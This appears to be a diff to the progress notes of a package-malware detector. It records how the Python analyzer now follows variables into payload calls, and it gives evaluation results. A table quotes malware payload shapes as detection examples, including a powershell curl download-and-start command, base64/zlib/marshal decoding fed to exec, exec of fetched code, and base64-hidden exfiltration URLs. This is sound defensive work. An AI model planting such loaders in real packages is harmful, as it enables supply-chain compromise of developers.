@@ -1048,10 +1048,49 @@ call-time code (raised only for a package taken as new; established packages' se
 MEDIUM). PyPI compromised releases stay 28/28; the 489 clean PyPI updates are unchanged.
 npm and crates are untouched (Python-only change).
 
+## PyPI first-release malware: what payloads do, through variables (done 2026-12-19)
+
+A structure-only probe of the 213 misses (call names, argument shapes, and which words of a
+fixed list such as `curl` or `powershell` their literals contain; no sample text) found two
+groups: 74 whose import-time code was a process, a request or `exec` that isn't a strong
+signal, and 139 with nothing at any severity (86 of them have no network, process or `exec`
+call at all: partial samples). Most of what was missed hid the payload's URL or command in a
+variable, which the Python analyzer didn't follow. It now does, and names five things a
+payload does:
+
+| What | Samples it alone catches | Example shape |
+|---|---|---|
+| `exec.download` (new): a download program run on a hardcoded URL | 35 | `subprocess.run(['powershell', '-Command', cmd])` with `cmd = f"curl https://h/x.exe -o {p}; start {p}"` (26 packages from 2024), `subprocess.run(['curl', ...])` |
+| hidden code: decoded through a lambda or a bound `decrypt`, downloaded then run, or a command decoded from base64 | 16 | `d = lambda x: marshal.loads(zlib.decompress(b32decode(b64decode(x))))`, then `exec(d(blob))` (13 packages from 2023); `exec(requests.get(u).text)`; `Popen([python, '-c', b64decode(blob)])` |
+| `exec.dropped` for a file saved from the network, then started | 8 | `urlretrieve(url, path)` in one function, `Popen(f'nohup {path} &', shell=True)` in another |
+| `net.send` through variables, `+`, `.format`, base64 hosts and request objects, in code that runs at install or import | 7 | `url = b64decode('...').decode() + f'?h={host}'`, then `urlopen(url)` (dependency-confusion probes); `Request(hook, data=...)` |
+
+Following URLs through variables in call-time code too would have caught 12 more (four clear
+exfiltration, the rest SMS bombers and token lookups) but raised pytest, virtualenv,
+scikit-learn and hypothesis taken as new, and rapidfuzz 4.0.0 as a clean update at HIGH (a dev
+script fetching Unicode data): API clients keep their service's URL in a variable and send to
+it from methods. Owner's choice: call-time sends still need the URL written in the call. Also:
+`urlretrieve(url, path)`'s path is not data sent, and a send to the cloud metadata service
+(`169.254.169.254`, pymongo's Azure helper) is local like one to `127.0.0.1`.
+
+| First-release eval | Malware HIGH+ (1,805) | Popular projects as new HIGH+ (489) | Clean PyPI updates HIGH+ (489) |
+|---|---|---|---|
+| Before | 1592 (88.2%) | 7 (1.4%) | 0 |
+| Variables followed in call-time code too (not kept) | 1670 (92.5%) | 11 (2.2%) | 1 |
+| **Kept** | **1658 (91.9%)** | **7 (1.4%)** | **0** |
+
+By year now: 2022 79.6%, 2023 98.1%, 2024 92.3%, 2025 76.0%, 2026 77.1%. No sample was lost.
+PyPI compromised releases stay 28/28, and five now say what their payload does rather than
+only that a process or a request is new: durabletask, telnyx and guardrails-ai "run a file it
+downloaded", mistralai and ultralytics "run a download program on a hardcoded URL".
+npm and crates are untouched: their analyzers emit none of the new facts, and no npm or crates
+eval finding sends to `169.254.*`. The live suites pass (npm 5/5, PyPI 4/4, crates 5/5).
+
 ## Next
 
-- First-release malware: 213 misses left (11.8%); per the probes, mostly partial samples
-  (2022) and import-time code that isn't a strong signal.
+- First-release malware: 147 misses left (8.1%); 121 show nothing at any severity (most have
+  no network, process or `exec` call: partial samples), the rest are call-time code that isn't
+  a strong signal.
 - PyPI call-time sends in young packages: pygments, fsspec, ipython and textual are HIGH when
   taken as new; worth a look at what they send.
 - Release 0.1: crates.io support in a tagged release, plus the write-up replaying the
